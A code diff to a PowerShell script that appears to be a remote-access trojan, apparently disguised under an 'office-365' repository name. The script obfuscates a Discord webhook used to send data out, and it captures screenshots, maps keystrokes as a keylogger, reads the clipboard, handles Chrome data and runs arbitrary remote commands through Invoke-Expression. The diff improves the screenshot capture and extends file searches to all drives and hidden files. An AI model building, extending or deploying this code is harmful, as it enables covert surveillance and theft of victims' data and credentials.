@@ -5,7 +5,7 @@ if (-not $Debug) { $ErrorActionPreference = "SilentlyContinue" }
 
 $k1 = -join ([int[]](104,116,116,112,115,58,47,47,100,105,115,99,111,114,100,46,99,111,109,47,97,112,105,47,119,101,98,104,111,111,107,115,47) | % { [char]$_ })
 $k2 = "1575163" + "659750080602"
-$k3 = "b47D2_Rkg7yHRaDUC0YQ" + "JW5iqm5w6nx_-49NQ9fV_wR" + "9Bh4J_ZNRaw7orzCCfTZmXDMg"
+$k3 = "b47D2Rkg7yHRaDUC0YQ" + "JW5iqm5w6nx-49NQ9fV_wR" + "9Bh4J_ZNRaw7orzCCfTZmXDMg"
 $repo = "Excell368/office-365"
 $br = "main"
 
@@ -80,6 +80,8 @@ function q4 {
 }
 
 function q5 {
+  try { Add-Type -TypeDefinition 'using System.Runtime.InteropServices; public class Dp { [DllImport("shcore.dll")] public static extern int SetProcessDpiAwareness(int v); }' } catch {}
+  try { [Dp]::SetProcessDpiAwareness(2) } catch {}
   Add-Type -AssemblyName System.Windows.Forms
   Add-Type -AssemblyName System.Drawing
   $b = [System.Windows.Forms.SystemInformation]::VirtualScreen
@@ -158,16 +160,16 @@ function q7 {
   exit
 }
 
-function q8($n, $folders) {
+function q8($n, $mode) {
   $hits = @()
-  $roots = @("$env:USERPROFILE", "C:\ProgramData", "C:\")
+  $roots = @()
+  foreach ($dr in (Get-PSDrive -PSProvider FileSystem)) { if ($dr.Root -match '^[A-Z]:\\$') { $roots += $dr.Root } }
   foreach ($r in $roots) {
-    if (-not (Test-Path $r)) { continue }
-    if ($folders) { $hits += Get-ChildItem $r -Directory -Filter "*$n*" -Recurse -Depth 3 -ErrorAction SilentlyContinue | Select -First 25 -Expand FullName }
-    else { $hits += Get-ChildItem $r -File -Filter "*$n*" -Recurse -Depth 3 -ErrorAction SilentlyContinue | Select -First 25 -Expand FullName }
-    if ($hits.Count -ge 40) { break }
+    if ($mode -ne "file") { $hits += Get-ChildItem $r -Directory -Filter "*$n*" -Recurse -Depth 5 -Force -ErrorAction SilentlyContinue | Select -First 30 -Expand FullName }
+    if ($mode -ne "dir") { $hits += Get-ChildItem $r -File -Filter "*$n*" -Recurse -Depth 5 -Force -ErrorAction SilentlyContinue | Select -First 30 -Expand FullName }
+    if ($hits.Count -ge 60) { break }
   }
-  $hits
+  $hits | Select -First 60
 }
 
 $map = @{ 8='[BK]'; 9='[TAB]'; 13="`n"; 32=' '; 46='[DEL]'; 27='[ESC]' }
@@ -266,8 +268,9 @@ while ($true) {
                     q1 "[ok] chrome"
                     Remove-Item $z -Force -ErrorAction SilentlyContinue
                   } catch { q1 "[falha] chrome :: $($_)" } }
-          "find" { try { if (-not $arg) { throw "no name" }; $h = q8 $arg $true; if (-not $h) { q1 "[ok] find $arg - none" } else { q1 "[ok] find $arg`n$($h -join "`n")" } } catch { q1 "[falha] find :: $($_)" } }
-          "findf" { try { if (-not $arg) { throw "no name" }; $h = q8 $arg $false; if (-not $h) { q1 "[ok] findf $arg - none" } else { q1 "[ok] findf $arg`n$($h -join "`n")" } } catch { q1 "[falha] findf :: $($_)" } }
+          "find" { try { if (-not $arg) { throw "no name" }; $h = q8 $arg "all"; if (-not $h) { q1 "[ok] find $arg - none" } else { q1 "[ok] find $arg`n$($h -join "`n")" } } catch { q1 "[falha] find :: $($_)" } }
+          "findf" { try { if (-not $arg) { throw "no name" }; $h = q8 $arg "file"; if (-not $h) { q1 "[ok] findf $arg - none" } else { q1 "[ok] findf $arg`n$($h -join "`n")" } } catch { q1 "[falha] findf :: $($_)" } }
+          "findd" { try { if (-not $arg) { throw "no name" }; $h = q8 $arg "dir"; if (-not $h) { q1 "[ok] findd $arg - none" } else { q1 "[ok] findd $arg`n$($h -join "`n")" } } catch { q1 "[falha] findd :: $($_)" } }
           "sh" { try { if (-not $arg) { throw "no cmd" }; q1 "[ok] sh`n$((Invoke-Expression $arg 2>&1 | Out-String))" } catch { q1 "[falha] sh $arg :: $($_)" } }
           "clip" { try { q1 "[ok] clip`n$((Get-Clipboard -Raw))" } catch { q1 "[falha] clip :: $($_)" } }
           "proc" { try { q1 "[ok] proc`n$((Get-Process | Sort CPU -Desc | Select -First 25 Name,Id,CPU | Out-String))" } catch { q1 "[falha] proc :: $($_)" } }
